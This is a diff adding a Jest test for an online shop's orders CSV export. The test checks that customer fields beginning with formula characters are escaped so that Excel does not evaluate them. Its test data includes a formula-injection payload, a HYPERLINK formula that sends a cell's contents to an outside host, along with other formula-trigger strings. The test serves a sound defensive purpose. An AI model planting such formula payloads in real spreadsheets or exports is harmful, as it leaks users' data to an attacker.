@@ -47,4 +47,17 @@ describe('the orders export', () => {
     expect(line).toContain(';Tunis;;Hoodie');
     expect(line!.endsWith('Paiement à la livraison;;')).toBe(true);
   });
+
+  it("never lets a customer's text run as a formula in Excel", () => {
+    const sly = { ...row, firstName: '=HYPERLINK("http://x.tn?"&F3)', lastName: 'X', email: '-2+3@x.tn', address: '+216 rue', city: '@SUM(1)', trackingNumber: '\t=1+1' };
+    const [, line] = ordersCsv([sly]).split(/\r\n(?=TV-|$)/);
+    const cells = line!.split(';');
+    expect(cells[3]).toBe(`"'=HYPERLINK(""http://x.tn?""&F3) X"`);
+    expect(cells[5]).toBe("'-2+3@x.tn");
+    expect(cells[6]).toBe("'+216 rue");
+    expect(cells[7]).toBe("'@SUM(1)");
+    expect(cells[16]).toBe("'\t=1+1");
+    // The amounts stay numbers
+    expect(cells.slice(11, 14)).toEqual(['184,500', '8,000', '192,500']);
+  });
 });
